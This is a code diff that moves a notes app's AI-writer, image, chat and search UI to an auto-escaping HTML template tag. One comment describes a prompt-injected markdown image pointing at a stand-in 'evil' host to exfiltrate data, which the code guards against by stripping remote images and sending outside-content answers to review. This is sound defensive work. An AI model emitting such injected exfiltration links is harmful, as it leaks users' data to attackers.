@@ -10,6 +10,8 @@
 (() => {
   const SJ = ((typeof TrellisSyncMerge === "object" && TrellisSyncMerge) || require("../../lib/sync-merge.js")).safeJSON; // safe JSON (lib/sync-merge.js; required in Node)
   if (typeof window === "undefined") return;
+  const { html, raw, rawOf } = HtmlTag; // js/core/html-tag.js, which js/core/ui-lazy.js loads before any Lazy group's files
+  const icH = rawOf(ic);
   // English lives in the catalogue (locales/en.json, embedded in js/i18n/i18n.js); fb only for strings not there yet
   // Strings this file uses that are not in the English catalogue embedded at start-up (locales/lazy.json): their English
   // is here, or the key itself would be shown ("errHttp").
@@ -205,7 +207,7 @@
   }
   const errText = e => (e && e.code === "not_granted" ? IT("errGrant") : e && e.code === "rate_limited" ? IT("errRate") : (e && e.message) || IT("errAny"));
   /** The "AI isn't available" notice with its reason and, outside claude.ai and the apps, a button to AI settings. */
-  const unavailableHTML = (st = status()) => `<div class="afa-off" role="status"><strong>${esc(IT("unavailable"))}</strong><span>${esc(st.why || "")}</span>${!isHost() && !isApp() ? `<button type="button" class="btn sm" data-act="afa-settings">${esc(IT("openSettings"))}</button>` : ""}</div>`;
+  const unavailableHTML = (st = status()) => String(html`<div class="afa-off" role="status"><strong>${IT("unavailable")}</strong><span>${st.why || ""}</span>${!isHost() && !isApp() ? html`<button type="button" class="btn sm" data-act="afa-settings">${IT("openSettings")}</button>` : ""}</div>`);
   ACT["afa-settings"] = () => { if (typeof closeModal === "function") closeModal(); if (S.openId && typeof closeDrawer === "function") closeDrawer(); go("settings/ai"); };
 
   /* -- image generation and transcription (OpenAI-compatible endpoints only) -- */
@@ -294,7 +296,7 @@
   /** Changes an answer that saw outside content leads to: into the review list (nothing is written before Apply). → Promise of the plan */
   const toReview = (ops, title, pv) => lzJS("core/html-tag").then(() => lzJS("ai/ai-build")).then(() => { const p = W.AIB.review(ops, title || IT("outsideReview", "Review these changes")); if (pv) p.prov = pv; return p; });
   /** The notice under an answer or result that saw outside content. */
-  const outsideNote = () => `<p class="muted afa-outside" role="note">${esc(IT("outsideNote", "Outside content was included (imported, shared or attached text). Changes from this answer go to a review list first."))}</p>`;
+  const outsideNote = () => String(html`<p class="muted afa-outside" role="note">${IT("outsideNote", "Outside content was included (imported, shared or attached text). Changes from this answer go to a review list first.")}</p>`);
   /** Whether a writer target holds outside text (its record, or a flag from the answer it came from). */
   const outsideTarget = tgt => !!(tgt && (tgt.outside || (tgt.taskId && outsideRec(S.tasks[tgt.taskId])) || (tgt.pageId && W.AFP && W.AFP.get && outsideRec(W.AFP.get(tgt.pageId))) || outsideRec({})));
 
@@ -348,28 +350,28 @@
   function writerHTML() {
     const st = status(); const tgt = WS.target || { text: "" };
     const scope = tgt.sel ? IT("scopeSel", 0, { count: tgt.sel.text.length }) : (tgt.text || "").trim() ? IT("scopeAll") : IT("scopeEmpty");
-    let h = `<h2>${esc(IT("writerTitle"))}</h2><p class="sub">${esc(scope)} · ${esc(st.ok ? st.label : IT("unavailable"))}</p>${outsideTarget(tgt) ? outsideNote() : ""}`;
-    if (!st.ok) return h + unavailableHTML(st) + `<div class="row-btns"><button type="button" class="btn" data-act="close-modal">${esc(IT("close"))}</button></div>`;
+    const h = [html`<h2>${IT("writerTitle")}</h2><p class="sub">${scope} · ${st.ok ? st.label : IT("unavailable")}</p>${outsideTarget(tgt) ? raw(outsideNote()) : ""}`];
+    if (!st.ok) return String(html`${h}${raw(unavailableHTML(st))}<div class="row-btns"><button type="button" class="btn" data-act="close-modal">${IT("close")}</button></div>`);
     const hasText = !!((tgt.sel && tgt.sel.text.trim()) || (tgt.text || "").trim());
-    h += `<form class="afa-ask" data-form="afa-ask"><input class="ctl" id="afaAsk" name="q" value="${esc(WS.ask)}" placeholder="${esc(IT("askPh"))}" aria-label="${esc(IT("act.ask"))}" autocomplete="off"><button class="btn primary sm" ${WS.busy ? "disabled" : ""}>${ic("spark")}${esc(IT("act.ask"))}</button></form>`;
-    h += `<div class="afa-acts" role="group" aria-label="${esc(IT("actions"))}">${ACTIONS.map(([a]) => `<button type="button" class="btn sm ${WS.action === a ? "on" : ""}" data-act="afa-run" data-v="${a}" ${WS.busy || !hasText ? "disabled" : ""}>${esc(actLabel(a))}</button>`).join("")}
-      <span class="afa-pair"><select class="ctl" id="afaTone" aria-label="${esc(IT("toneL"))}" data-act-change="afa-tone">${TONES.map(([v, l]) => `<option value="${v}" ${WS.tone === v ? "selected" : ""}>${esc(IT("tone." + v, l))}</option>`).join("")}</select><button type="button" class="btn sm" data-act="afa-run" data-v="tone" ${WS.busy || !hasText ? "disabled" : ""}>${esc(actLabel("tone"))}</button></span>
-      <span class="afa-pair"><select class="ctl" id="afaLang" aria-label="${esc(IT("langL"))}" data-act-change="afa-lang">${LANGS.map(l => `<option value="${esc(l)}" ${WS.lang === l ? "selected" : ""}>${esc(langLabel(l))}</option>`).join("")}</select><button type="button" class="btn sm" data-act="afa-run" data-v="translate" ${WS.busy || !hasText ? "disabled" : ""}>${esc(actLabel("translate"))}</button></span>
-      ${st.images && (tgt.taskId || tgt.pageId) ? `<button type="button" class="btn sm" data-act="afa-run" data-v="image" ${WS.busy ? "disabled" : ""}>${esc(actLabel("image"))}</button>` : ""}</div>`;
-    if (WS.busy) h += `<p class="muted afa-busy" role="status">${esc(IT("thinking"))}</p>`;
-    if (WS.error) h += `<p class="afa-err" role="alert">${esc(WS.error)}</p>`;
+    h.push(html`<form class="afa-ask" data-form="afa-ask"><input class="ctl" id="afaAsk" name="q" value="${WS.ask}" placeholder="${IT("askPh")}" aria-label="${IT("act.ask")}" autocomplete="off"><button class="btn primary sm" ${WS.busy ? "disabled" : ""}>${icH("spark")}${IT("act.ask")}</button></form>`);
+    h.push(html`<div class="afa-acts" role="group" aria-label="${IT("actions")}">${ACTIONS.map(([a]) => html`<button type="button" class="btn sm ${WS.action === a ? "on" : ""}" data-act="afa-run" data-v="${a}" ${WS.busy || !hasText ? "disabled" : ""}>${actLabel(a)}</button>`)}
+      <span class="afa-pair"><select class="ctl" id="afaTone" aria-label="${IT("toneL")}" data-act-change="afa-tone">${TONES.map(([v, l]) => html`<option value="${v}" ${WS.tone === v ? "selected" : ""}>${IT("tone." + v, l)}</option>`)}</select><button type="button" class="btn sm" data-act="afa-run" data-v="tone" ${WS.busy || !hasText ? "disabled" : ""}>${actLabel("tone")}</button></span>
+      <span class="afa-pair"><select class="ctl" id="afaLang" aria-label="${IT("langL")}" data-act-change="afa-lang">${LANGS.map(l => html`<option value="${l}" ${WS.lang === l ? "selected" : ""}>${langLabel(l)}</option>`)}</select><button type="button" class="btn sm" data-act="afa-run" data-v="translate" ${WS.busy || !hasText ? "disabled" : ""}>${actLabel("translate")}</button></span>
+      ${st.images && (tgt.taskId || tgt.pageId) ? html`<button type="button" class="btn sm" data-act="afa-run" data-v="image" ${WS.busy ? "disabled" : ""}>${actLabel("image")}</button>` : ""}</div>`);
+    if (WS.busy) h.push(html`<p class="muted afa-busy" role="status">${IT("thinking")}</p>`);
+    if (WS.error) h.push(html`<p class="afa-err" role="alert">${WS.error}</p>`);
     if (WS.items) {
       const t = tgt.taskId && S.tasks[tgt.taskId];
-      h += `<div class="afa-res"><div class="lbl">${esc(IT("itemsFound", 0, { count: WS.items.length }))}</div>${WS.items.length ? `<div class="stack afa-items">${WS.items.map((x, i) => `<label class="switch"><input type="checkbox" checked data-afa-item="${i}"><span>${esc(x.title)}${x.due ? ` <span class="chip">${esc(x.due)}</span>` : ""}</span></label>`).join("")}</div>
-        <label class="lbl">${esc(IT("addAs"))}<select class="ctl" id="afaDest">${t ? `<option value="sub">${esc(IT("destSub", 0, { name: t.title.slice(0, 60) }))}</option>` : ""}${t && t.projectId && S.projects[t.projectId] ? `<option value="project">${esc(IT("destProj", 0, { name: S.projects[t.projectId].name }))}</option>` : ""}<option value="inbox">${esc(IT("destInbox"))}</option></select></label>` : `<p class="muted">${esc(IT("noItems"))}</p>`}
-        <div class="row-btns"><button type="button" class="btn" data-act="afa-discard">${esc(IT("discard"))}</button>${WS.items.length ? `<button type="button" class="btn primary" data-act="afa-items-apply">${esc(IT("createItems"))}</button>` : ""}</div></div>`;
+      h.push(html`<div class="afa-res"><div class="lbl">${IT("itemsFound", 0, { count: WS.items.length })}</div>${WS.items.length ? html`<div class="stack afa-items">${WS.items.map((x, i) => html`<label class="switch"><input type="checkbox" checked data-afa-item="${i}"><span>${x.title}${x.due ? html` <span class="chip">${x.due}</span>` : ""}</span></label>`)}</div>
+        <label class="lbl">${IT("addAs")}<select class="ctl" id="afaDest">${t ? html`<option value="sub">${IT("destSub", 0, { name: t.title.slice(0, 60) })}</option>` : ""}${t && t.projectId && S.projects[t.projectId] ? html`<option value="project">${IT("destProj", 0, { name: S.projects[t.projectId].name })}</option>` : ""}<option value="inbox">${IT("destInbox")}</option></select></label>` : html`<p class="muted">${IT("noItems")}</p>`}
+        <div class="row-btns"><button type="button" class="btn" data-act="afa-discard">${IT("discard")}</button>${WS.items.length ? html`<button type="button" class="btn primary" data-act="afa-items-apply">${IT("createItems")}</button>` : ""}</div></div>`);
     } else if (WS.img) {
-      h += `<div class="afa-res"><img class="afa-img" src="${esc(WS.img.url)}" alt="${esc(WS.img.prompt)}"><div class="row-btns"><button type="button" class="btn" data-act="afa-discard">${esc(IT("discard"))}</button><button type="button" class="btn" data-act="afa-retry">${esc(IT("retry"))}</button><button type="button" class="btn primary" data-act="afa-img-insert">${esc(IT("insertImg"))}</button></div></div>`;
+      h.push(html`<div class="afa-res"><img class="afa-img" src="${WS.img.url}" alt="${WS.img.prompt}"><div class="row-btns"><button type="button" class="btn" data-act="afa-discard">${IT("discard")}</button><button type="button" class="btn" data-act="afa-retry">${IT("retry")}</button><button type="button" class="btn primary" data-act="afa-img-insert">${IT("insertImg")}</button></div></div>`);
     } else if (WS.result || WS.action) {
-      if (!WS.busy) h += `<div class="afa-res"><div class="lbl">${esc(actLabel(WS.action))}</div><textarea class="ctl afa-out" id="afaResult" aria-label="${esc(IT("resultL"))}">${esc(WS.result)}</textarea>${(() => { const hs = W.TrellisSafe ? TrellisSafe.remoteImages(WS.result) : []; return hs.length ? `<p class="px-msg err rtc-warn" role="status" data-rtc-remote-img>${esc(TrellisSafe.t("aiRemote", "This text loads content from other sites ({hosts}): images, media or styles. They load, and those sites see it, whenever the text is displayed. Remove them unless you expect them.", { hosts: hs.slice(0, 4).map(h => (h === "?" ? TrellisSafe.t("aiRemoteUnknown", "an address hidden in styles") : h)).join(", ") }))}</p>` : ""; })() /* rtc (SUP-02) */}
-        <div class="row-btns"><button type="button" class="btn" data-act="afa-discard">${esc(IT("discard"))}</button><button type="button" class="btn" data-act="afa-retry">${esc(IT("retry"))}</button>${tgt.apply ? `<button type="button" class="btn" data-act="afa-insert">${esc(IT("insert"))}</button>${WS.action !== "continue" && hasText ? `<button type="button" class="btn primary" data-act="afa-replace">${esc(tgt.sel ? IT("replaceSel") : IT("replaceAll"))}</button>` : ""}` : `<button type="button" class="btn primary" data-act="afa-copy">${esc(IT("copy"))}</button>`}</div></div>`;
+      if (!WS.busy) h.push(html`<div class="afa-res"><div class="lbl">${actLabel(WS.action)}</div><textarea class="ctl afa-out" id="afaResult" aria-label="${IT("resultL")}">${WS.result}</textarea>${(() => { const hs = W.TrellisSafe ? TrellisSafe.remoteImages(WS.result) : []; return hs.length ? html`<p class="px-msg err rtc-warn" role="status" data-rtc-remote-img>${TrellisSafe.t("aiRemote", "This text loads content from other sites ({hosts}): images, media or styles. They load, and those sites see it, whenever the text is displayed. Remove them unless you expect them.", { hosts: hs.slice(0, 4).map(h => (h === "?" ? TrellisSafe.t("aiRemoteUnknown", "an address hidden in styles") : h)).join(", ") })}</p>` : ""; })() /* rtc (SUP-02) */}
+        <div class="row-btns"><button type="button" class="btn" data-act="afa-discard">${IT("discard")}</button><button type="button" class="btn" data-act="afa-retry">${IT("retry")}</button>${tgt.apply ? html`<button type="button" class="btn" data-act="afa-insert">${IT("insert")}</button>${WS.action !== "continue" && hasText ? html`<button type="button" class="btn primary" data-act="afa-replace">${tgt.sel ? IT("replaceSel") : IT("replaceAll")}</button>` : ""}` : html`<button type="button" class="btn primary" data-act="afa-copy">${IT("copy")}</button>`}</div></div>`);
     }
-    return h + (WS.result || WS.items || WS.img ? "" : `<div class="row-btns"><button type="button" class="btn" data-act="close-modal">${esc(IT("close"))}</button></div>`);
+    return String(html`${h}${WS.result || WS.items || WS.img ? "" : html`<div class="row-btns"><button type="button" class="btn" data-act="close-modal">${IT("close")}</button></div>`}`);
   }
   /** Redraw the writer dialog in place (keeping the typed question), or open it. */
   function renderWriter() {
@@ -505,15 +507,15 @@
   /** The picture dialog's body: the claude.ai notice, or the source picture, style choices, prompt form and result. */
   function imgHTML() {
     const o = IMG.o; const re = o.mode === "restyle";
-    let h = `<h2>${esc(LX(re ? "aimg.restyleT" : "aimg.genT"))}</h2>`;
-    if (imgAvail() !== "ok") return h + `<p class="afa-off" role="status" data-aimg="host">${esc(imgAvail() === "host" ? LX("aimg.host") : IT("noImages"))}</p><div class="row-btns"><button type="button" class="btn" data-act="close-modal">${esc(IT("close"))}</button></div>`;
-    if (re) h += `<div class="aimg-src"><img src="${esc(o.src)}" alt=""></div><div class="afa-acts" role="radiogroup" aria-label="${esc(LX("aimg.style"))}">${STYLES.map(([k]) => `<button type="button" class="btn sm ${IMG.style === k ? "on" : ""}" role="radio" aria-checked="${IMG.style === k}" data-act="aimg-style" data-v="${k}" ${IMG.busy ? "disabled" : ""}>${esc(LX("aimg." + k))}</button>`).join("")}</div>`;
-    h += `<form class="afa-ask" data-form="aimg-run"><input class="ctl" name="q" value="${esc(IMG.q)}" placeholder="${esc(LX("aimg.ph"))}" aria-label="${esc(LX("aimg.ph"))}" autocomplete="off"><button class="btn primary sm" ${IMG.busy ? "disabled" : ""}>${ic("spark")}${esc(IT("generate"))}</button></form>`;
-    if (IMG.busy) h += `<p class="muted afa-busy" role="status">${esc(LX("aimg.busy"))}</p>`;
-    if (IMG.error) h += `<p class="afa-err" role="alert">${esc(IMG.error)}</p>`;
-    if (IMG.out) h += `<div class="afa-res"><img class="afa-img" src="${esc(IMG.out.url)}" alt="${esc(imgPrompt().slice(0, 200))}"><div class="row-btns"><button type="button" class="btn" data-act="aimg-discard">${esc(IT("discard"))}</button>${o.replace ? `<button type="button" class="btn" data-act="aimg-put" data-v="replace">${esc(LX("aimg.replace"))}</button>` : ""}<button type="button" class="btn primary" data-act="aimg-put" data-v="insert">${esc(LX("aimg.insert"))}</button></div></div>`;
-    else h += `<div class="row-btns"><button type="button" class="btn" data-act="close-modal">${esc(IT("close"))}</button></div>`;
-    return h;
+    const h = [html`<h2>${LX(re ? "aimg.restyleT" : "aimg.genT")}</h2>`];
+    if (imgAvail() !== "ok") return String(html`${h}<p class="afa-off" role="status" data-aimg="host">${imgAvail() === "host" ? LX("aimg.host") : IT("noImages")}</p><div class="row-btns"><button type="button" class="btn" data-act="close-modal">${IT("close")}</button></div>`);
+    if (re) h.push(html`<div class="aimg-src"><img src="${o.src}" alt=""></div><div class="afa-acts" role="radiogroup" aria-label="${LX("aimg.style")}">${STYLES.map(([k]) => html`<button type="button" class="btn sm ${IMG.style === k ? "on" : ""}" role="radio" aria-checked="${IMG.style === k}" data-act="aimg-style" data-v="${k}" ${IMG.busy ? "disabled" : ""}>${LX("aimg." + k)}</button>`)}</div>`);
+    h.push(html`<form class="afa-ask" data-form="aimg-run"><input class="ctl" name="q" value="${IMG.q}" placeholder="${LX("aimg.ph")}" aria-label="${LX("aimg.ph")}" autocomplete="off"><button class="btn primary sm" ${IMG.busy ? "disabled" : ""}>${icH("spark")}${IT("generate")}</button></form>`);
+    if (IMG.busy) h.push(html`<p class="muted afa-busy" role="status">${LX("aimg.busy")}</p>`);
+    if (IMG.error) h.push(html`<p class="afa-err" role="alert">${IMG.error}</p>`);
+    if (IMG.out) h.push(html`<div class="afa-res"><img class="afa-img" src="${IMG.out.url}" alt="${imgPrompt().slice(0, 200)}"><div class="row-btns"><button type="button" class="btn" data-act="aimg-discard">${IT("discard")}</button>${o.replace ? html`<button type="button" class="btn" data-act="aimg-put" data-v="replace">${LX("aimg.replace")}</button>` : ""}<button type="button" class="btn primary" data-act="aimg-put" data-v="insert">${LX("aimg.insert")}</button></div></div>`);
+    else h.push(html`<div class="row-btns"><button type="button" class="btn" data-act="close-modal">${IT("close")}</button></div>`);
+    return String(html`${h}`);
   }
   /** Show (or redraw) the picture dialog with the current state IMG. */
   function renderImg() {
@@ -619,7 +621,8 @@
   AiSwitch.set("writer:after", meta => {
     if (!meta || (meta.kind !== "afp-page" && meta.kind !== "afp-task")) return;
     const tools = $("#viewBody .afp-tools"); if (!tools || tools.querySelector(".afa-btn") || $("#viewBody .afp-locked")) return;
-    tools.insertAdjacentHTML("beforeend", `<button type="button" class="btn sm afa-btn" data-act="afa-page-open" title="${esc(IT("aiTip"))}">${ic("spark")}<span>${esc(IT("aiBtn"))}</span></button>`);
+    tools.insertAdjacentHTML("beforeend", String(html`<button type="button" class="btn sm afa-btn" data-act="afa-page-open" title="${IT("aiTip")}">${icH("spark")}<span>${IT("aiBtn")}</span></button>`));
+
   });
   /** The heading row above the drawer's notes, where the AI button goes. → element or null */
   function notesHead() {
@@ -632,7 +635,8 @@
   function decorateDrawer() {
     const h = notesHead(); if (!h || h.querySelector(".afa-btn")) return;
     const wrap = h.querySelector(".hstack") || h;
-    wrap.insertAdjacentHTML("beforeend", `<button type="button" class="btn sm afa-btn" data-act="afa-open" title="${esc(IT("aiTip"))}" aria-label="${esc(IT("aiBtn"))}">${ic("spark")}<span>${esc(IT("aiShort"))}</span></button>`);
+    wrap.insertAdjacentHTML("beforeend", String(html`<button type="button" class="btn sm afa-btn" data-act="afa-open" title="${IT("aiTip")}" aria-label="${IT("aiBtn")}">${icH("spark")}<span>${IT("aiShort")}</span></button>`));
+
   }
   AiSwitch.set("writer:drawer", () => decorateDrawer());
   /* Ctrl/Cmd+J in the notes; "/ai " at the start of a line opens Ask AI. */
@@ -686,18 +690,20 @@
   /** A database property type for an AI field kind: renders the value, or a Fill button while empty. */
   const fieldType = (kind, label) => ({
     label, ai: true,
-    render: (task, prop) => { const v = getV(task, prop); return v ? `<span class="afa-field" title="${esc(v)}">${esc(v)}</span>` : `<span class="afa-field muted">${esc(AF.busy[task.id + (prop && prop.id)] ? IT("thinking") : "—")}</span>`; },
+    render: (task, prop) => { const v = getV(task, prop); return String(v ? html`<span class="afa-field" title="${v}">${v}</span>` : html`<span class="afa-field muted">${AF.busy[task.id + (prop && prop.id)] ? IT("thinking") : "—"}</span>`); },
     edit: (task, prop, el) => {
       if (!el) return;
       const st = status(); const v = getV(task, prop);
-      el.innerHTML = `<div class="afa-fedit"><span class="afa-field">${esc(v || "")}</span>${st.ok ? `<button type="button" class="btn sm" data-afa-fill="1">${ic("spark")}${esc(v ? IT("regen") : IT("generate"))}</button>` : `<span class="muted">${esc(IT("unavailable"))}</span>`}</div>`;
+      el.innerHTML = String(html`<div class="afa-fedit"><span class="afa-field">${v || ""}</span>${st.ok ? html`<button type="button" class="btn sm" data-afa-fill="1">${icH("spark")}${v ? IT("regen") : IT("generate")}</button>` : html`<span class="muted">${IT("unavailable")}</span>`}</div>`);
+
       const b = el.querySelector("[data-afa-fill]"); if (b) b.addEventListener("click", ev => { ev.preventDefault(); ev.stopPropagation(); b.disabled = true; fillField(task.id, prop, kind).then(() => { if (el.isConnected) fieldType(kind, label).edit(S.tasks[task.id], prop, el); }); });
     },
     parse: s => String(s == null ? "" : s),
     compare: (a, b) => String((a && a.text) || a || "").localeCompare(String((b && b.text) || b || "")),
     fill: (task, prop) => fillField(task.id, prop, kind),
     /* wave 9 (w9a, FULL-APPFLOWY 112): each AI translation property has its own target language (field.lang), set in the Properties dialog */
-    pmRow: kind !== "aiTranslate" ? undefined : f => `<select class="ctl sm w9a-trlang" data-act-change="w9a-tr-lang" data-x="${esc(f.id)}" aria-label="${esc(LX("w9a.trLang", "Translate into"))}" title="${esc(LX("w9a.trLang", "Translate into"))}"><option value="">${esc(LX("w9a.trLangDef", "Writer's language ({lang})", { lang: langLabel(WS.lang || "English") }))}</option>${LANGS.map(l => `<option value="${esc(l)}" ${f.lang === l ? "selected" : ""}>${esc(langLabel(l))}</option>`).join("")}</select>`,
+    pmRow: kind !== "aiTranslate" ? undefined : f => String(html`<select class="ctl sm w9a-trlang" data-act-change="w9a-tr-lang" data-x="${f.id}" aria-label="${LX("w9a.trLang", "Translate into")}" title="${LX("w9a.trLang", "Translate into")}"><option value="">${LX("w9a.trLangDef", "Writer's language ({lang})", { lang: langLabel(WS.lang || "English") })}</option>${LANGS.map(l => html`<option value="${l}" ${f.lang === l ? "selected" : ""}>${langLabel(l)}</option>`)}</select>`),
+
   });
   ACT["w9a-tr-lang"] = el => {
     const id = el.dataset.x; const p = Object.values(S.projects).find(x => (x.fields || []).some(f => f.id === id)); if (!p) return;
@@ -776,8 +782,8 @@
     let h = typeof notesMarkdownHTML === "function" ? notesMarkdownHTML(src) : esc(src).replace(/\n/g, "<br>");
     h = h.replace(/AFACITE(\d+)X/g, (m, i) => {
       const [k, id] = ids[+i];
-      if (k === "p") { const p = W.AFP && W.AFP.get && W.AFP.get(id); const tt = p ? String(p.title || "Untitled") : ""; return p ? `<button type="button" class="chip btnchip afa-cite" data-act="nav" data-route="page-${esc(p.id)}" title="${esc(tt)}">${esc(tt.slice(0, 40))}</button>` : ""; }
-      const t = S.tasks[id]; return t ? `<button type="button" class="chip btnchip afa-cite" data-act="open" data-id="${esc(t.id)}" title="${esc(t.title)}">${esc(t.title.slice(0, 40))}</button>` : ""; });
+      if (k === "p") { const p = W.AFP && W.AFP.get && W.AFP.get(id); const tt = p ? String(p.title || "Untitled") : ""; return p ? String(html`<button type="button" class="chip btnchip afa-cite" data-act="nav" data-route="page-${p.id}" title="${tt}">${tt.slice(0, 40)}</button>`) : ""; }
+      const t = S.tasks[id]; return t ? String(html`<button type="button" class="chip btnchip afa-cite" data-act="open" data-id="${t.id}" title="${t.title}">${t.title.slice(0, 40)}</button>`) : ""; });
     // rtc (SUP-02): a model answer never loads a remote image by itself (prompt-injected ![](https://evil/?d=…) exfiltration)
     return W.TrellisSafe ? W.TrellisSafe.aiHTML(h) : h.replace(/<img\b[^>]*>/gi, "");
   }
@@ -797,11 +803,11 @@
   function renderChat() { if (S.route === "ai-chat" && !S.search && typeof renderBody === "function") { renderBody(); const l = $(".afa-chat-log"); if (l) l.scrollTop = l.scrollHeight; } }
   BODY["afa-chat"] = () => {
     const st = status(); const src = chatSrc() || []; const projs = Object.values(S.projects).filter(p => !p.deletedAt && p.status !== "archived").sort((a, b) => a.name.localeCompare(b.name));
-    const chk = (v, l) => `<label class="chip btnchip ${src.includes(v) ? "on" : ""}"><input type="checkbox" hidden data-act-change="afa-chat-src" value="${esc(v)}" ${src.includes(v) ? "checked" : ""}>${esc(l)}</label>`;
-    return `<div class="afa-chat">${st.ok ? "" : unavailableHTML(st)}
-      <div class="filters afa-src"><span class="lbl">${esc(IT("sources"))}</span><button type="button" class="chip btnchip ${src.length ? "" : "on"}" data-act="afa-chat-all">${esc(IT("srcAll"))}</button>${chk("__loose", IT("srcLoose"))}${chk("__ref", IT("srcRef"))}${W.AFP && W.AFP.pages ? chk("__pages", IT("srcPages")) : ""}${projs.map(p => chk(p.id, p.name)).join("")}</div>
-      <div class="afa-chat-log" aria-live="polite">${CH.msgs.length ? CH.msgs.map(m => `<div class="afa-msg ${m.role}">${m.role === "user" ? esc(m.content) : citeHTML(m.content) + (m.outside ? outsideNote() : "")}</div>`).join("") : `<p class="muted">${esc(IT("chatEmpty"))}</p>`}${CH.busy ? `<div class="afa-msg assistant muted">${esc(IT("thinking"))}</div>` : ""}${CH.error ? `<p class="afa-err" role="alert">${esc(CH.error)}</p>` : ""}</div>
-      <form class="afa-chat-form" data-form="afa-chat"><textarea class="ctl" name="q" id="afaChatQ" rows="2" placeholder="${esc(IT("chatPh"))}" aria-label="${esc(IT("chatPh"))}" ${st.ok ? "" : "disabled"}></textarea><div class="hstack"><button class="btn primary" ${st.ok && !CH.busy ? "" : "disabled"}>${ic("spark")}${esc(IT("send"))}</button>${CH.msgs.length ? `<button type="button" class="btn" data-act="afa-chat-clear">${esc(IT("newChat"))}</button>` : ""}</div></form></div>`;
+    const chk = (v, l) => html`<label class="chip btnchip ${src.includes(v) ? "on" : ""}"><input type="checkbox" hidden data-act-change="afa-chat-src" value="${v}" ${src.includes(v) ? "checked" : ""}>${l}</label>`;
+    return String(html`<div class="afa-chat">${st.ok ? "" : raw(unavailableHTML(st))}
+      <div class="filters afa-src"><span class="lbl">${IT("sources")}</span><button type="button" class="chip btnchip ${src.length ? "" : "on"}" data-act="afa-chat-all">${IT("srcAll")}</button>${chk("__loose", IT("srcLoose"))}${chk("__ref", IT("srcRef"))}${W.AFP && W.AFP.pages ? chk("__pages", IT("srcPages")) : ""}${projs.map(p => chk(p.id, p.name))}</div>
+      <div class="afa-chat-log" aria-live="polite">${CH.msgs.length ? CH.msgs.map(m => html`<div class="afa-msg ${m.role}">${m.role === "user" ? m.content : html`${raw(citeHTML(m.content))}${m.outside ? raw(outsideNote()) : ""}`}</div>`) : html`<p class="muted">${IT("chatEmpty")}</p>`}${CH.busy ? html`<div class="afa-msg assistant muted">${IT("thinking")}</div>` : ""}${CH.error ? html`<p class="afa-err" role="alert">${CH.error}</p>` : ""}</div>
+      <form class="afa-chat-form" data-form="afa-chat"><textarea class="ctl" name="q" id="afaChatQ" rows="2" placeholder="${IT("chatPh")}" aria-label="${IT("chatPh")}" ${st.ok ? "" : "disabled"}></textarea><div class="hstack"><button class="btn primary" ${st.ok && !CH.busy ? "" : "disabled"}>${icH("spark")}${IT("send")}</button>${CH.msgs.length ? html`<button type="button" class="btn" data-act="afa-chat-clear">${IT("newChat")}</button>` : ""}</div></form></div>`);
   };
   bodyLayers("afa-chat");
   ACT["form:afa-chat"] = f => { const q = f.q.value; f.q.value = ""; chatSend(q); };
@@ -835,10 +841,10 @@
     AiSwitch.set("writer:search", (a, inner) => { // the "body:search" layer of js/settings/ai-switch.js
       const h = inner(a); const q = S.search; if (!q || !String(q).trim()) return h;
       const st = status(); const mine = OV.q === q;
-      const box = !st.ok ? `<div class="afa-ov card"><span class="afa-ov-h">${ic("spark")}${esc(IT("ovTitle"))}</span><span class="muted">${esc(IT("unavailable"))} · ${esc(st.why)}</span></div>`
-        : mine && (OV.text || OV.busy || OV.error) ? `<div class="afa-ov card" aria-live="polite"><div class="afa-ov-h">${ic("spark")}${esc(IT("ovTitle"))}<button type="button" class="icon-btn sm" data-act="afa-ov-x" aria-label="${esc(IT("close"))}">${ic("x")}</button></div>${OV.busy ? `<p class="muted">${esc(IT("thinking"))}</p>` : OV.error ? `<p class="afa-err">${esc(OV.error)}</p>` : `<div class="afa-ov-t">${citeHTML(OV.text)}</div>`}</div>`
-          : `<div class="afa-ov card"><button type="button" class="btn sm" data-act="afa-ov">${ic("spark")}${esc(IT("ovAsk"))}</button></div>`;
-      return box + h;
+      const box = !st.ok ? html`<div class="afa-ov card"><span class="afa-ov-h">${icH("spark")}${IT("ovTitle")}</span><span class="muted">${IT("unavailable")} · ${st.why}</span></div>`
+        : mine && (OV.text || OV.busy || OV.error) ? html`<div class="afa-ov card" aria-live="polite"><div class="afa-ov-h">${icH("spark")}${IT("ovTitle")}<button type="button" class="icon-btn sm" data-act="afa-ov-x" aria-label="${IT("close")}">${icH("x")}</button></div>${OV.busy ? html`<p class="muted">${IT("thinking")}</p>` : OV.error ? html`<p class="afa-err">${OV.error}</p>` : html`<div class="afa-ov-t">${raw(citeHTML(OV.text))}</div>`}</div>`
+          : html`<div class="afa-ov card"><button type="button" class="btn sm" data-act="afa-ov">${icH("spark")}${IT("ovAsk")}</button></div>`;
+      return String(box) + h;
     });
   }
 
@@ -851,12 +857,12 @@
     const st = status(); const d = dict(); const auds = (t.attachments || []).filter(a => /^audio\//.test(a.type || ""));
     const open = !!(S.ui.afaTxOpen || {})[t.id] || !!TX()[t.id];
     const listening = d && DICT.target === "afa" && DICT.state !== "idle";
-    return `<details class="afa-meet" ${open ? "open" : ""} data-afa-meet="${esc(t.id)}"><summary class="section-t">${esc(IT("meetTitle"))}</summary>
-      ${st.ok ? "" : unavailableHTML(st)}
-      <textarea class="ctl afa-tx" id="afaTx" rows="4" placeholder="${esc(IT("txPh"))}" aria-label="${esc(IT("txL"))}">${esc(TX()[t.id] || "")}</textarea>
-      <div class="hstack afa-tx-btns">${d ? `<button type="button" class="btn sm ${listening ? "on" : ""}" data-act="afa-dict" aria-pressed="${!!listening}">${esc(listening ? IT("dictStop") : IT("dictStart"))}</button>` : ""}
-      ${st.stt ? auds.map(a => `<button type="button" class="btn sm" data-act="afa-stt" data-v="${esc(a.id)}">${esc(IT("sttBtn", 0, { name: a.name.slice(0, 30) }))}</button>`).join("") : ""}
-      <button type="button" class="btn sm primary" data-act="afa-meet" ${st.ok ? "" : "disabled"}>${ic("spark")}${esc(IT("meetBtn"))}</button></div></details>`;
+    return String(html`<details class="afa-meet" ${open ? "open" : ""} data-afa-meet="${t.id}"><summary class="section-t">${IT("meetTitle")}</summary>
+      ${st.ok ? "" : raw(unavailableHTML(st))}
+      <textarea class="ctl afa-tx" id="afaTx" rows="4" placeholder="${IT("txPh")}" aria-label="${IT("txL")}">${TX()[t.id] || ""}</textarea>
+      <div class="hstack afa-tx-btns">${d ? html`<button type="button" class="btn sm ${listening ? "on" : ""}" data-act="afa-dict" aria-pressed="${!!listening}">${listening ? IT("dictStop") : IT("dictStart")}</button>` : ""}
